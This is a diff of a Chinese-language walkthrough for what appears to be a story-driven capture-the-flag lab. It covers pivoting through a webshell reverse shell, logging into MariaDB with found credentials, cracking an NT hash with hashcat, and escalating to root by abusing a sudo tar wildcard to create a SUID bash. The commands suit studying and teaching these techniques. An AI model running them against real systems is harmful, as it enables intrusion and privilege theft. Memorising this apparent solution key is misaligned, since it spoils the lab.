@@ -44,8 +44,8 @@
 ### 7. Pivot 進 RELAY（不再能從攻擊機直接 SSH）
 - 發現：`nmap -p- TARGET` 只看得到 frontier 的兩個 port，relay 沒有映射任何 port 出來——但它跟 frontier 在同一個 dmz 網段（172.20.1.0/24），container 間互通
 - 測試：先用 5. 的 webshell 開一個 bash reverse shell 回自己的 nc listener，再用 `python3 -c 'import pty; pty.spawn("/bin/bash")'` 升級成真正的互動式 TTY（否則 ssh 密碼提示打不進去），然後在這個真終端機裡打 `ssh sysadmin@172.20.1.12`，密碼 `Ldgr-Duty#4471`（webmail SYS-4419 那封信給的，**不是** webmail 的 B2-4301-70122611——各主機一組）
-- 成功：拿到 RELAY 上 sysadmin 的 shell
-- 下一步：這台是 dual-homed，掃內部服務（`3000` API、`3306` MariaDB）
+- 成功：拿到 RELAY 上 sysadmin 的 shell；登入訊息指向 `~/duty_log.txt`，說明索引在哪個資料庫、API 為什麼不完整、其餘卷宗去了 CAIRN
+- 下一步：依日誌查資料庫裡的 10733，再看 `/etc/ledger/`
 
 ### 8. LEDGER API
 - 發現：`127.0.0.1:3000` 沒對外開 port，但這是在 relay 自己的 shell 裡打，本機服務直接 `127.0.0.1` 就能連
@@ -54,9 +54,9 @@
 - 下一步：有個叫 CAIRN 的東西存在、而且目前狀態異常，去找它實際的位址跟帳密
 
 ### 9. MariaDB（要調參數才連得上）
-- 發現：預設 client 遠端連線會被要求 TLS（`ERROR 2026 ... SSL is required`）；另外不要省略 `-h`，也不要用 `localhost` 或 `127.0.0.1`
-- 測試：`mariadb -h relay.internal -u root -p'S3cretDB!2024' --skip-ssl ledger`（要寫 `relay.internal` 或這台的 IP；`localhost`、`127.0.0.1` 會被當成 `root@localhost`，得到 `ERROR 1698 Access denied`）
-- 成功：加 `--skip-ssl` 之後連上，`SELECT * FROM service_accounts` 拿到：CAIRN Fileshare / sysadmin / cairn.internal——密碼欄是 **NT hash** `094a00b344f30bd97254e4626887f893`（不是明文，備註寫「crack 它，或 pass-the-hash」）；Gateway Maintenance SSH / backup / `bkp_9Vq2-Lr7Tz`（明文，次要路徑，已不是 backup/backup）；三筆死線索。另有 `dependent_case_index`（28 筆背景資料）、`system_migration_log`（第一次點名 ONI Section III / Cmdr. Petrov）、`correspondence_register`（家屬來信登記，optional）
+- 發現：`duty_log.txt` 說 sandbox 與正式索引共用 root，所以信箱那組帳密可用
+- 測試：在 RELAY 上 `mariadb -u root -p'S3cretDB!2024' ledger`（從攻擊機用新版 client 時加 `-h` 與 `--skip-ssl`）
+- 成功：`SELECT * FROM service_accounts` 拿到：CAIRN Fileshare / sysadmin / cairn.internal——密碼欄是 **NT hash** `094a00b344f30bd97254e4626887f893`（不是明文，備註寫「crack 它，或 pass-the-hash」）；Gateway Maintenance SSH / backup / `bkp_9Vq2-Lr7Tz`（明文，次要路徑，已不是 backup/backup）；三筆死線索。另有 `dependent_case_index`（28 筆背景資料）、`system_migration_log`（第一次點名 ONI Section III / Cmdr. Petrov）、`correspondence_register`（家屬來信登記，optional）
 - 下一步：破 CAIRN Fileshare 的 NT hash（`hashcat -m 1000 rockyou` → `microfilm`）或留著 pass-the-hash；`service_accounts` 沒有 CAIRN Records Terminal 的帳密，去查檔案系統
 
 ### 10. sync.conf
@@ -122,6 +122,7 @@
 - 下一步：四個推理節點——(0) 17. 已經做過的案件結果/編號重建；(1) 102 說三份、沒寫哪三份 vs 105 列出四筆，要自己數出少了哪一筆、誰簽的；(2) 用 16. 的訓練名冊把 07-B 代號還原成 Farrow（名冊是片段，要用 105 的批次統計「Skopje 1」排除第二人），發現 Kade 說的跟官方紀錄矛盾；(3) 106 給出第三個互相矛盾的版本，遊戲不解答哪個真——都做完之後去提權
 
 ### 20. 本機提權（sudo tar 萬用字元 + GTFOBins）
+- 動機：106 說監測資料每晚備份在這台 → `/var/backups/cairn/07-B/` 的紀錄把保管狀態指向 `CR-2547-0031` → `~/vault_notes.txt` 說正本在 root 的家目錄，且每晚快照用 sudo 執行
 - 發現：沒有 cron / PATH hijack / world-writable 腳本。`sudo -l` 顯示一條規則：`(root) NOPASSWD: /usr/bin/tar -czf /var/backups/cairn/records-*.tgz /srv/share/*`——binary/flag/路徑都釘死，但用了 sudoers 的 `*`，而 `*` 連空白都匹配，所以能在後面再掛額外的 tar 選項
 - 測試：`cd /srv/share`，`sudo /usr/bin/tar -czf /var/backups/cairn/records-x.tgz /srv/share/public --checkpoint=1 --checkpoint-action=exec=/tmp/x.sh`（`x.sh` 內容 `cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash`，GTFOBins「tar」條目）
 - 成功：`/tmp/rootbash -p` → `euid=0(root)`
